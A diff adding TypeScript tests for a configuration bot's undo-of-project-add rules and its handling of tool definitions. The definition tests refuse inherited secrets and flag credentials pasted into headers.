+  assert.deepEqual(fits(UNDO_ADD, NODE, gone.config, gone.history, fromServer()), { ok: false, why: '`laptop` has no project `clientsite`' });
+  // In no organisation's name too; Owen on laptop may.
+  assert.equal(fits(ask.edit, ask.on, s.config, s.history, fromServer({ org: undefined, sandboxes: ['caldora'] })).ok, false);
+  assert.deepEqual(fits(ask.edit, ask.on, s.config, s.history, onLaptop({ sandboxes: ['caldora'] })), { ok: true });
+  // A project of Bluefin, or of none, added on laptop is the ask's to undo from afar.
+  for (const organisation of ['bluefin', undefined]) {
+    const t = step({ config: before, history: [] }, add({ organisation }), NODE, onLaptop());
+    assert.deepEqual(fits(UNDO_ADD, NODE, t.config, t.history, fromServer()), { ok: true }, String(organisation));
+  }
+});
+
+test("fits: 'Undo once the add is undone' — Owen's second `undo project:clientsite` on vm is refused: vm has no project clientsite, and `aven add` makes it again", () => {
+  let s = added();
+  s = step(s, UNDO_ADD, NODE, onVm());
+  const again = undoAsk(project('clientsite'), s.history);
+  assert.deepEqual(again, { on: NODE, edit: UNDO_ADD });
+  assert.deepEqual(fits(again.edit, again.on, s.config, s.history, onVm()), { ok: false, why: '`vm` has no project `clientsite`: `aven add` makes it again' });
+  // And the add, asked again, makes it anew.
+  assert.deepEqual(fits(ADD_CLIENTSITE, NODE, s.config, s.history, onVm()), { ok: true });
+});
+
+test('fits refuses: the undo of an add once the project was changed by hand since the add', () => {
+  const s = added(add({ organisation: 'bluefin', plug: ['tracker', 'server/monitoring'] }));
+  const byHand = (change: (p: ProjectJson) => ProjectJson): ConfigJson => ({ ...s.config, projects: s.config.projects.map((p) => (p.slug === 'clientsite' ? change(p) : p)) });
+  const cases: [string, ConfigJson][] = [
+    ['a field its operators set', byHand((p) => ({ ...p, gitFlow: 'direct' }))],
+    ['another repository', byHand((p) => ({ ...p, repos: [...(p.repos as string[]), 'bluefin/clientsite-theme'] }))],
+    ['a tool taken out', byHand((p) => ({ ...p, tools: ['tracker'] }))],
+    ['its organisation', byHand(({ organisation: _, ...p }) => p)],
+  ];
+  for (const [what, config] of cases) {
+    refused(UNDO_ADD, NODE, config, s.history, onVm(), /^`clientsite` was changed outside the bot since its add, so it is not what the add left: removing `clientsite` is the work of `vm`'s operators in the files$/);
+    assert.ok(what);
+  }
+  // Written again in another order, it is what the add left: its tools as a set, its fields as values.
+  const reordered = byHand(({ slug, repos, organisation, tools }) => ({ tools: [...tools!].reverse(), organisation, repos, slug }));
+  assert.deepEqual(fits(UNDO_ADD, NODE, reordered, s.history, onVm()), { ok: true });
+});
+
+test("fits refuses: a project's own `undo` whose last line is its add, naming `node`", () => {
+  const s = added();
+  assert.deepEqual(fits({ undo: true }, project('clientsite'), s.config, s.history, onVm()), {
+    ok: false,
+    why: 'the last change of `clientsite` is its add, and taking a project out is a change of `node`, not of `project:clientsite`',
+  });
+  // And the undo of an add asked on the project.
+  refused(UNDO_ADD, project('clientsite'), s.config, s.history, onVm(), /^the undo of an add is a change of `node`, not of `project:clientsite`$/);
+});
+
+test("undoAsk: a typed undo is the node's while the project's last line is the node's, and the project's once a change of its tools follows", () => {
+  let s = added();
+  assert.deepEqual(undoAsk(project('clientsite'), s.history), { on: NODE, edit: UNDO_ADD });
+  // A project named with its node is left as typed: only that node's history says which undo it is (D19), and it
+  // asks this again with its own name taken off. On laptop, the add of laptop's own clientsite does not send
+  // `project:vm/clientsite` to vm's `node`; nor does vm's own line, named so.
+  const laptopOwn = step({ config: LAPTOP, history: [] }, add(), NODE, onLaptop());
+  assert.deepEqual(undoAsk(project('clientsite'), laptopOwn.history), { on: NODE, edit: UNDO_ADD });
+  for (const history of [laptopOwn.history, s.history]) {
+    assert.deepEqual(undoAsk(project('clientsite', 'vm'), history), { on: project('clientsite', 'vm'), edit: { undo: true } });
+  }
+  s = step(s, { plug: 'tracker' }, project('clientsite'), onVm());
+  assert.deepEqual(undoAsk(project('clientsite'), s.history), { on: project('clientsite'), edit: { undo: true } });
+  // That undo gives back the tools the add wrote, and the project's own undos go on from there: the add is no
+  // longer its last change, so the node's undo of it does not fit.
+  s = step(s, { undo: true }, project('clientsite'), onVm());
+  assert.deepEqual(toolsOf(s.config, 'clientsite'), ['server/monitoring']);
+  assert.deepEqual(undoAsk(project('clientsite'), s.history), { on: project('clientsite'), edit: { undo: true } });
+  refused(UNDO_ADD, NODE, s.config, s.history, onVm(), /^the last change of `clientsite` in the history is not its add: removing `clientsite` is the work of `vm`'s operators in the files$/);
+  // A project its operators wrote in the files: its own undo, and the node's has no add to undo. A definition's
+  // line on the node names no project and counts for none.
+  const defined = step({ config: FRESH_VM, history: [] }, { define: { ...TRACKER, name: 'issues' } }, NODE, onVm());
+  assert.deepEqual(undoAsk(project('ops'), defined.history), { on: project('ops'), edit: { undo: true } });
+  refused({ undo: true, project: 'ops' }, NODE, defined.config, defined.history, onVm(), /^the last change of `ops` in the history is not its add/);
+});
+
+test('apply throws on the undo of an add of no project: fits comes first', () => {
+  assert.throws(() => apply(UNDO_ADD, NODE, FRESH_VM, []), /no project clientsite to take out/);
+});
+
+// ── a definition does not inherit an earlier tool's secrets (review of 1.3) ──────────────────────
+
+test("fits refuses: a definition named as a tool whose secrets this machine still keeps, saying to unset them first", () => {
+  const keeps = (tool: string): boolean => tool === 'tracker';
+  assert.deepEqual(define({}, at('server', { keepsSecrets: keeps })), {
+    ok: false,
+    why: "`server` still keeps secrets of an earlier tool named `tracker`, and a new tool must not inherit them: unset them first on `server` with `aven secret unset tracker <NAME>`, then define it",
+  });
+  assert.deepEqual(define({ name: 'issues' }, at('server', { keepsSecrets: keeps })), { ok: true });
+  // A token pasted into the same definition is told as exposed first: that answer cannot wait.
+  refusedDefinition({ headers: { Authorization: `Bearer ${TOKEN}` } }, /^header `Authorization` holds a credential: treat it as exposed/, at('server', { keepsSecrets: keeps }));
+  // Absent, it is not checked.
+  assert.deepEqual(define({}), { ok: true });
+});
+
+test("fits: 'A token in the chat' — the answer says to define the tool naming `${secret:NAME}`, and only then `aven secret set`, which takes a defined tool alone", () => {
+  const order = /, and define the tool with the credential named `\$\{secret:NAME\}` in a header, then put its value on `server` with `aven secret set tracker NAME`$/;
+  for (const headers of [{ Authorization: `Bearer ${TOKEN}` }, { 'X-Api-Key': 'k3y-0f-the-tracker' }, { Cookie: 'session=7Hq2mZ9pL4xR1aa' }]) {
+    const w = why(define({ headers }));
+    assert.match(w, order);
+    assert.doesNotMatch(w, /\bfirst\b|\bbefore\b/, 'nothing asks for the value before the tool is defined');
+  }
+  // The bot's own setting in a header is answered with the same two steps, in the same order.
+  assert.match(why(define({ headers: { Authorization: 'Bearer ${SLACK_BOT_TOKEN}' } })), / — define the tool with the credential named `\$\{secret:NAME\}` in a header, then put its value on `server` with `aven secret set tracker NAME`$/);
 });
